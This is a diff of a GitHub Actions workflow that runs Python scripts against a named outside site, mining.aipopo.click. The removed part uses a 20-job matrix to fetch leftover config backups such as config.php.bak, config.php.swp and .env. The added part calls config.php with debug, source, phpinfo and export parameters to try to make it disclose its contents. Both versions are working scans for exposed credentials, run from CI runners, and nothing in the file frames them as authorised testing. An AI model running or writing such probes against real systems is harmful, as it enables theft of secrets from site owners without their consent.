@@ -4,20 +4,12 @@ on:
 jobs:
   quick:
     runs-on: ubuntu-latest
-    strategy:
-      max-parallel: 20
-      matrix:
-        idx: [0,1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19]
     steps:
-      - name: cfgback
-        env:
-          IDX: ${{ matrix.idx }}
+      - name: cfgparams
         run: |
           python3 - <<'PY'
-          import os,requests
-          B='https://mining.aipopo.click/backend/config/'; ps=['config.php.bak','config.php.old','config.php~','config.php.swp','config.php.save','config.php.orig','config.php.tmp','config.php.txt','config.php.backup','config.bak','config.php.bak2','config.php.1','config.php.2026','config.php.disabled','config.phps','config.php.src','config.php.copy','.env','.env.bak','config.php.inc']
-          p=ps[int(os.environ['IDX'])]
-          try:
-            r=requests.get(B+p,timeout=15); print('CB',os.environ['IDX'],p,r.status_code,len(r.content),'SPA' if 'CryptoMine' in r.text else ('WAF' if '网站防火墙' in r.text else repr(r.text[:220])),flush=True)
-          except Exception as e: print('CB',os.environ['IDX'],p,'ERR',str(e)[:80],flush=True)
+          import requests
+          B='https://mining.aipopo.click/backend/config/config.php'
+          for q in [{},{'debug':'1'},{'source':'1'},{'phpinfo':'1'},{'test':'1'},{'export':'1'},{'raw':'1'},{'json':'1'},{'show':'1'}]:
+            r=requests.get(B,params=q,timeout=10); print('CP',q,r.status_code,len(r.content),repr(r.text[:240]),flush=True)
           PY
